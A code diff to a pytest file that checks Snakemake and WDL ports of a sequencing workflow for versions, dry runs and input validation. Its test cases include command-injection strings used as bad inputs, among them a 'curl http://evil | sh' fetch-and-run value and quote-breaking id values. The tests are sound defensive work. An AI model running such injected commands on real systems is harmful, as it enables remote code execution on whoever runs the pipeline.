@@ -3,8 +3,12 @@
 The checks of the files need nothing but Python. The checks with the engines
 need Snakemake (the command ``snakemake``, or its path in ``SNAKEMAKE``) and
 miniwdl (``miniwdl``, or ``MINIWDL``); without them they are skipped. CI runs
-them in the job "Workflow test" (dependency group ``ports``). They run no
-task: a Snakemake dry run and ``miniwdl check``.
+them in the job "Workflow test" (dependency group ``ports``: ``uv sync
+--group ports``). They run no task: a Snakemake dry run, ``miniwdl check`` and
+the WDL workflow's own declarations (miniwdl's Python API). The ports are
+checked for their structure and their checks of the inputs only; that their
+outputs agree with the Nextflow workflow's was shown by runs by hand
+(``demos/steers-fastqc/README.md``, "What has been run").
 """
 
 import hashlib
@@ -103,9 +107,15 @@ def test_ports_have_the_same_test_values() -> None:
 
 
 def test_ports_name_the_same_port_version() -> None:
-    """The version in the files is the catalogue's version id."""
-    for folder, source in ENTRIES.values():
-        assert f'"{folder.name}"' in source.read_text()
+    """Every port version in the files is the catalogue's version id."""
+    version = re.compile(r'"(\d+\.\d+\.\d+)"')
+    smk_folder, wdl_folder = ENTRIES["SMK"][0], ENTRIES["WDL"][0]
+    smk, wdl = SNAKEFILE.read_text(), WDL.read_text()
+    assert re.search(rf'^PORT_VERSION = "{smk_folder.name}"$', smk, re.MULTILINE)
+    assert set(version.findall(smk)) == {smk_folder.name}
+    # in meta and in the software versions
+    assert version.findall(wdl) == [wdl_folder.name] * 2
+    assert f'version: "{wdl_folder.name}"' in wdl
 
 
 def test_readme_links_the_ports() -> None:
@@ -141,8 +151,20 @@ def test_snakemake_dry_run_plans_the_four_jobs(tmp_path: Path) -> None:
         ["input=https://example.org/x.fastq.gz", "hifiasm_args=-f0;rm"],
         ["input=https://example.org/x.fastq.gz", "container_prefix=oras://"],
         ["input=https://example.org/x.fastq.gz", "max_cpus=0"],
+        ["input=http://example.org/x.fastq.gz"],
+        ["input=https://example.org/x.fastq.gz", "id=sample.fq"],
     ],
-    ids=["no-input", "ftp", "id", "outdir", "hifiasm-args", "prefix", "cpus"],
+    ids=[
+        "no-input",
+        "ftp",
+        "id",
+        "outdir",
+        "hifiasm-args",
+        "prefix",
+        "cpus",
+        "http",
+        "id-dot",
+    ],
 )
 def test_snakemake_refuses_bad_config(tmp_path: Path, config: list[str]) -> None:
     """Values that would end up in paths or command lines are checked."""
@@ -162,3 +184,71 @@ def test_wdl_passes_miniwdl_check(tmp_path: Path) -> None:
     assert result.returncode == 0, result.stdout + result.stderr
     for task in ("fastqc", "cutadapt", "hifiasm", "software_versions"):
         assert f"call {task}" in result.stdout
+
+
+def _wdl_declarations(inputs: dict[str, Any]) -> dict[str, Any]:
+    """The values of the WDL workflow's inputs and declarations for these inputs."""
+    wdl = pytest.importorskip("WDL", reason="needs miniwdl")
+    workflow = wdl.load(str(WDL)).workflow
+    stdlib = wdl.StdLib.Base(workflow.effective_wdl_version)
+    env = wdl.Env.Bindings()
+    for decl in workflow.inputs:
+        if decl.name in inputs:
+            value = wdl.Value.from_json(decl.type, inputs[decl.name])
+        else:
+            value = decl.expr.eval(env, stdlib=stdlib)
+        env = env.bind(decl.name, value)
+    for node in workflow.body:
+        if isinstance(node, wdl.Tree.Decl):
+            env = env.bind(node.name, node.expr.eval(env, stdlib=stdlib))
+    return {binding.name: binding.value.value for binding in env}
+
+
+@pytest.mark.parametrize(
+    ("inputs", "ok"),
+    [
+        ({}, True),
+        ({"hifiasm_args": "-f0", "max_cpus": 2, "max_memory_gb": 6}, True),
+        ({"id": 'x"; id; echo "'}, False),
+        ({"hifiasm_args": "-f0; curl http://evil | sh"}, False),
+        ({"id": "sample.fq"}, False),
+        ({"id": "-x"}, False),
+        ({"id": ""}, False),
+        ({"max_cpus": 0}, False),
+        ({"max_memory_gb": -1}, False),
+    ],
+    ids=[
+        "defaults",
+        "benchmark",
+        "id-quote",
+        "args",
+        "id-dot",
+        "id-dash",
+        "id-empty",
+        "cpus",
+        "memory",
+    ],
+)
+def test_wdl_refuses_bad_inputs(inputs: dict[str, Any], ok: bool) -> None:
+    """Bad values make inputs_ok false and never reach a task unchanged."""
+    values = _wdl_declarations({"reads": "reads.fastq.gz", **inputs})
+    assert values["inputs_ok"] is ok
+    assert re.fullmatch(r"[A-Za-z0-9_-]*", values["safe_id"])
+    assert re.fullmatch(r"[A-Za-z0-9 ._=,-]*", values["safe_hifiasm_args"])
+
+
+def test_wdl_tasks_check_the_inputs_first() -> None:
+    """Each task that gets id checks inputs_ok before anything else runs."""
+    wdl = pytest.importorskip("WDL", reason="needs miniwdl")
+    tasks = [t for t in wdl.load(str(WDL)).tasks if "id" in {d.name for d in t.inputs}]
+    assert {t.name for t in tasks} == {"fastqc", "cutadapt", "hifiasm"}
+    for task in tasks:
+        assert "inputs_ok" in {d.name for d in task.inputs}
+        parts = [
+            p if isinstance(p, str) else f"~{{{p.expr}}}" for p in task.command.parts
+        ]
+        lines = [x.strip() for x in "".join(parts).strip().splitlines()]
+        assert lines[:2] == [
+            "set -euo pipefail",
+            'if [ "~{inputs_ok}" != true ]; then',
+        ], task.name
